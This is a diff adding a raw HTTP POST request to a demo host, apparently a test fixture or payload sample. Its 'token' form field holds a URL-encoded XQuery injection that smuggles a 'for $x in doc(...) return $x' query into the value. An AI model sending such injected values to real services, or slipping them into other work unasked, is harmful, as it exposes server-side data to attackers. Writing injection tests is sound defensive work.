@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 44
+Connection: close
+
+token=for%0a$x%0ain%0adoc('x')%0areturn%0a$x
